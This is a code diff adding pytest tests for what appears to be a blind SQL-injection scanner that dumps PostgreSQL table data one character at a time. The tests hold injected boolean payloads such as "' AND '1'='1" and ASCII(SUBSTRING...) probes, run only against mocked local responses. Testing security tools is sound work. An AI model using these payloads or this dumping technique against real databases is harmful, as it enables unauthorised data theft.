@@ -1764,6 +1764,130 @@ def test_postgresql_boolean_dump_preserves_null_text_and_bytea(monkeypatch):
     assert any("ORDER BY ctid LIMIT 1 OFFSET 0" in expression for expression in seen)
 
 
+def test_postgresql_dump_predicates_fit_current_lab_limit_with_compact_range():
+    import re
+    from urllib.parse import parse_qs, urlsplit
+    from swarm.engines.sql import engine as sql_engine
+    from swarm.engines.sql.adapters.postgresql import dump_cell_expression
+
+    url = "http://127.0.0.1:8080/?id=1"
+    true_body = b"<html>record found</html>"
+    false_body = b"<html>no record</html>"
+    baseline = response(url, true_body)
+    expression = dump_cell_expression("public", "lab_accounts", "display_name", 2)
+    token = "V"
+    payloads = []
+
+    def request(candidate):
+        value = parse_qs(urlsplit(candidate).query)["id"][0]
+        payloads.append(value)
+        assert len(value.encode("utf-8")) <= 512
+        if "LENGTH(COALESCE" in value:
+            threshold = int(re.search(r"\)\)>(\d+)\)-- $", value).group(1))
+            matched = len(token) > threshold
+        elif "NOT BETWEEN 32 AND 126" in value:
+            matched = False
+        elif "<32 OR" in value:
+            matched = False
+        elif "ASCII(SUBSTRING" in value:
+            match = re.search(r",(\d+),1\)\)>(\d+)\)-- $", value)
+            assert match is not None
+            position, threshold = map(int, match.groups())
+            code = ord(token[position - 1]) if position <= len(token) else 0
+            matched = code > threshold
+        else:
+            matched = value.endswith("'1'='1")
+        return response(candidate, true_body if matched else false_body)
+
+    context = classify_parameter_context("id", "1")
+    _predicate, scalar = sql_engine._generic_boolean_scalar_extractor(
+        url, "id", "1", context, request, lambda *_args: None, baseline,
+        "' AND '1'='1", "' AND '1'='2",
+    )
+    assert scalar(expression, 1024, "LENGTH", "SUBSTRING") == "V"
+    assert any("NOT BETWEEN 32 AND 126" in value for value in payloads)
+    assert not any("<32 OR" in value for value in payloads)
+
+
+def test_postgresql_boolean_dump_preserves_empty_unicode_and_binary_and_repeats(monkeypatch):
+    from swarm.engines.sql import engine as sql_engine
+
+    endpoint = "https://example.test/item?id=1"
+    baseline = response(endpoint, b"<html>record</html>")
+    tokens = {
+        '"id"': "V2d3432",
+        '"text_value"': "V" + "Cebu · 日本語".encode("utf-8").hex(),
+        '"empty_text"': "V",
+        '"nullable"': "N",
+        '"raw"': "B00ff",
+    }
+    calls = {}
+
+    def fake_extractor(*args, **kwargs):
+        def predicate(_expression):
+            return True
+
+        def scalar(expression, max_length, length_function, substring_function):
+            if "SELECT 'R'" in expression:
+                return "R" if "OFFSET 0" in expression else ""
+            for fragment, token in tokens.items():
+                if fragment in expression:
+                    calls[fragment] = calls.get(fragment, 0) + 1
+                    return token
+            raise AssertionError(expression)
+        return predicate, scalar
+
+    monkeypatch.setattr(sql_engine, "_generic_boolean_scalar_extractor", fake_extractor)
+    rows = sql_engine.dump_postgresql_table_data(
+        endpoint, "id", lambda _url: baseline,
+        schema_name="public", table_name="edge_values",
+        columns=("id", "text_value", "empty_text", "nullable", "raw"),
+        boolean_true_suffix=" AND 1=1",
+        boolean_false_suffix=" AND 1=2",
+        baseline=baseline,
+    )
+    assert rows == (("-42", "Cebu · 日本語", "", "[NULL]", "0x00FF"),)
+    assert set(calls) == set(tokens)
+    assert all(count == 2 for count in calls.values())
+
+
+@pytest.mark.parametrize(
+    ("first", "second", "message"),
+    [
+        ("V31", "V32", "not repeatable"),
+        ("Vzz", "Vzz", "malformed cell metadata"),
+        ("Vff", "Vff", "not valid UTF-8"),
+    ],
+)
+def test_postgresql_boolean_dump_rejects_untrusted_cell_results(
+    monkeypatch, first, second, message
+):
+    from swarm.engines.sql import engine as sql_engine
+
+    endpoint = "https://example.test/item?id=1"
+    baseline = response(endpoint, b"<html>record</html>")
+    cell_values = iter((first, second))
+
+    def fake_extractor(*args, **kwargs):
+        def predicate(_expression):
+            return True
+
+        def scalar(expression, max_length, length_function, substring_function):
+            if "SELECT 'R'" in expression:
+                return "R" if "OFFSET 0" in expression else ""
+            return next(cell_values)
+        return predicate, scalar
+
+    monkeypatch.setattr(sql_engine, "_generic_boolean_scalar_extractor", fake_extractor)
+    with pytest.raises(ValueError, match=message):
+        sql_engine.dump_postgresql_table_data(
+            endpoint, "id", lambda _url: baseline,
+            schema_name="public", table_name="edge_values",
+            columns=("id",), boolean_true_suffix=" AND 1=1",
+            boolean_false_suffix=" AND 1=2", baseline=baseline,
+        )
+
+
 def test_postgresql_boolean_dump_rejects_more_than_eight_columns():
     from swarm.engines.sql.engine import dump_postgresql_table_data
 
